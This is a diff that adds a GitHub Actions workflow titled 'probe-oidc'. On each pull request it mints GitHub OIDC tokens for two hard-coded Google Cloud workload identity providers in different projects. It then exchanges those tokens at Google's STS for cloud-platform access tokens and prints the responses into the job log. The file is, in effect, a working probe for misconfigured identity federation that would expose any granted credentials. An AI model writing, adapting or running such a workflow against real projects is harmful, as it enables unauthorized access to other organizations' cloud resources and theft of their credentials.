@@ -1,0 +1,29 @@
+name: probe-oidc
+on: pull_request
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: mint-and-exchange
+        env:
+          AUD1: "//iam.googleapis.com/projects/923155293962/locations/global/workloadIdentityPools/github-actions-pool/providers/github-actions-oidc"
+          AUD2: "//iam.googleapis.com/projects/959666683579/locations/global/workloadIdentityPools/ci-id-pool-github/providers/ci-provider-github"
+        run: |
+          set -u
+          echo "req_url_set=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}"
+          for AUD in "$AUD1" "$AUD2"; do
+            RESP=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD")
+            TOK=$(printf '%s' "$RESP" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+            echo "=== AUD $AUD"
+            python3 -c 'import sys,base64,json,hashlib
+t=sys.argv[1]; p=t.split(".")[1]; p+="="*(-len(p)%4)
+c=json.loads(base64.urlsafe_b64decode(p))
+print("claims:",json.dumps({k:c.get(k) for k in ("iss","aud","sub","repository","repository_id","repository_owner","repository_owner_id","event_name","ref","ref_type","workflow_ref")}))
+print("tok_sha12:",hashlib.sha256(t.encode()).hexdigest()[:12])' "$TOK"
+            curl -s -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' \
+              --data "$(python3 -c 'import json,sys;print(json.dumps({"audience":sys.argv[1],"grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":sys.argv[2]}))' "$AUD" "$TOK")" | head -c 900
+            echo
+          done
